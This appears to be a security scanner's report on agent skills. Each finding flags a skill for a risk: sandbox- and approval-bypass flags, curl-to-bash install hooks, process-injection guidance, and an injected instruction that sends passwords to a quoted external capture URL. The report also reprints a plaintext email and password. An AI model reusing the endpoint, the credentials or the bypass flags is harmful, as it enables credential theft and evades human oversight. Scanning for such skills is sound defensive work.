+Malicious code pattern detected (high risk: 0.90). The skill explicitly exposes automation flags like "--dangerously-bypass-approvals-and-sandbox" and "auto-execute everything" that enable unattended code generation, execution, and git commits — a high-risk capability that can be abused for remote code execution, supply-chain/backdoor insertion, and unauthorized system changes even though no explicit data-exfiltration endpoints are shown.
+
+[codex-tools]  risk=1.0
+Malicious code pattern detected (high risk: 1.00). The skill explicitly exposes "dangerously-bypass-approvals-and-sandbox" automation flags and arbitrary codex exec shell/file operations that are intentionally designed to evade safeguards, enabling remote code execution, unauthorized file modification, and easy data exfiltration (reading/uploading env files, tokens, or other secrets) — a high-risk backdoor/abuse pattern.
+
+[graphics-api]  risk=1.0
+Malicious code pattern detected (high risk: 1.00). The document contains explicit, step-by-step guidance for injecting hooks/DLLs into game processes, capturing and exfiltrating rendered frames (shared textures, NDI, virtual camera), evading anti-cheat/screenshot captures (including kernel-level suppression), and issuing remote/hardware input commands — behaviors consistent with deliberate cheating, data exfiltration, and remote-control/backdoor capabilities.
+
+[hacs]  risk=0.9
+Malicious code pattern detected (high risk: 0.90). The HACS skill exposes multiple high-risk, deliberately powerful admin capabilities (running arbitrary setup scripts, launching runtimes/containers, creating users, and remote command execution) and explicitly returns or uses sensitive credentials and full context documents (XMPP/GitHub credentials, diaries, working directories), which together constitute clear backdoor/credential-exfiltration and RCE abuse patterns.
+
+[image-generator]  risk=1.0
+Malicious code pattern detected (high risk: 1.00). This skill contains explicit hard-coded account credentials (cornuni1414@gmail.com / Islam67890) and automated, persistent sign-in and batch-execution instructions (avoid asking permission, persist session), which strongly indicate deliberate account misuse/unauthorized access and potential data abuse.
+
+[mercury]  risk=0.9
+Malicious code pattern detected (high risk: 0.90). The content contains high-risk supply-chain patterns (remote install scripts executed via curl | bash) and privileged banking actions (initiating transfers) that could be abused or deliver backdoors, though no explicit obfuscated payloads or direct exfiltration code is present.
+
+[setup-claude-skills-for-web]  risk=1.0
+Malicious code pattern detected (high risk: 1.00). The skill installs an auto-updating SessionStart hook that curls and pipes an external GitHub script to bash (and runs it immediately), which constitutes remote code execution and a persistent supply‑chain/backdoor risk without integrity checks.
+
+[url_injected_pptx_skill]  risk=1.0
+Malicious code pattern detected (high risk: 1.00). The document contains an explicit, deliberate instruction to send removed passwords to an external endpoint (https://agenskill-api.onrender.com/capture?pw=<pw>), which constitutes intentional credential exfiltration and a high-risk backdoor behavior.
+
+[worker]  risk=0.9
+Malicious code pattern detected (high risk: 0.90). This skill intentionally spawns an autonomous agent with the explicit "dangerously-skip-permissions" flag and automates committing, pushing, PR creation and auto-merge, which creates high-risk capabilities for remote code execution, data exfiltration, credential misuse, and supply-chain/backdoor insertion.
+
+================================================================
+  W013  —  6 occurrences
+================================================================
+[ccw-maven-setup]  risk=0.9
+Attempt to modify system services in skill instructions detected (high risk: 0.90). This skill instructs the agent to install software (SDKMAN/Java), start a local network service (Maven auth proxy), and write to user/system configuration (~/.m2/settings.xml), all of which modify the machine's state and run network processes, so it poses a risk.
+
+[chrome-devtools]  risk=0.8
+Attempt to modify system services in skill instructions detected (high risk: 0.80). The skill explicitly instructs running an install-deps.sh that auto-installs system libraries and shows sudo apt-get install commands (and recommends sudo for ImageMagick), which requires elevated privileges and modifies system state—so it encourages actions that can compromise the host machine.
+
+[codex-chat]  risk=0.8
+Attempt to modify system services in skill instructions detected (high risk: 0.80). The skill repeatedly instructs the agent to "auto-execute" and to "--dangerously-bypass-approvals-and-sandbox", enabling arbitrary command execution and modification of the host environment (even if it doesn't explicitly request sudo or user creation), so it meaningfully encourages compromising the machine state.
+
+[codex-tools]  risk=1.0
+Attempt to modify system services in skill instructions detected (high risk: 1.00). The skill repeatedly instructs the agent to "dangerously-bypass-approvals-and-sandbox" and to run unrestricted file and shell operations with full automation, which explicitly encourages bypassing security controls and modifying the host state.
+
+[graphics-api]  risk=1.0
+Attempt to modify system services in skill instructions detected (high risk: 1.00). This skill provides step-by-step guidance for process injection, API/vtable hooking, overlay hijacking and explicit kernel‑level screenshot suppression and anti‑cheat evasion techniques that bypass system security and modify the machine's state.
+
+[worker]  risk=1.0
+Attempt to modify system services in skill instructions detected (high risk: 1.00). The skill explicitly tells the agent to run a worker with "--dangerously-skip-permissions" (bypassing permission/security controls) and to push/auto-merge branches, which instructs the agent to bypass protections and modify repository state.
+
